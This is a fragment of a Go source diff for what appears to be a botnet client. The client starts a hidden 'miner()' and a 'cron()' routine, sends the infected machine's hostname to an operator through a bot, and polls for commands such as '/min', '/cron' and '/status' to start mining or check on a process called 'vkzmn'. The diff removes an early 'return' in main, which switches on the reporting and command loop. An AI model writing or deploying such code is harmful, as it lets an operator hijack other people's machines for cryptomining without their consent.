@@ -62,6 +62,7 @@ go miner()
 
 go cron()
   
+//github failed execute miner and cron 
 
 }
 
@@ -84,35 +85,31 @@ msg_string :=  string(msg_by)
 //fmt.Println(msg_string)
 
 if strings.Contains(msg_string, "/min") {
-
 miner()
-
 }
-
 
 
 if strings.Contains(msg_string, "/cron") {
-
 cron()
 
-
 }
-
 
 
 
 if strings.Contains(msg_string, "/status") {
-
 fmt.Println("pegando o status do vkzmn")
-
 status  := proc()
-
 if (status == "ok") {  bot( "vkzmn_ok" ) ; return  } 
- 
 bot("vkzmn not ok")
 
 
 } }  }
+
+
+
+
+
+
 
 
 
@@ -124,15 +121,12 @@ func main(){
 for {
 
 
-
-
 secret()
 
-
-return
-
 machine_name  := uname_n() 
+
 bot("machine "   + machine_name + " listen ....")
+
 //send name of the machine by bot
 
 fmt.Println("get msg ..")
@@ -140,7 +134,6 @@ fmt.Println("get msg ..")
 get_msg() //get msg  by operator 
 
 fmt.Println("time 100 sec to get msg ..")
-
 
 time.Sleep(100    * time.Second)
 
